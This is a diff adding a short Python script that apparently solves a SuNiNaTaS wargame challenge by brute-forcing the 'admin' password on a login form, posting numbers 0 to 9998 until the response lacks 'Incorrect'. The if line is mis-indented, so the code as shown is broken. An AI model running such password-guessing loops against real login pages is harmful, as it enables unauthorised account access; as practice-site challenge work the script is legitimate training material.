@@ -1,0 +1,19 @@
+import requests
+
+url = 'http://suninatas.com/challenge/web08/web08.asp'
+s = requests.Session()
+
+for i in range(0, 9999):
+    dat = {
+        'id' : 'admin',
+        'pw' : i
+    }
+
+    temp = s.post(url, data = dat)
+
+  if(temp.text.find('Incorrect' ) == -1):
+        print('Right pw is %d' % i)
+        print(temp.text)
+        break
+    else:
+        print('%d is wrong pw' % i)
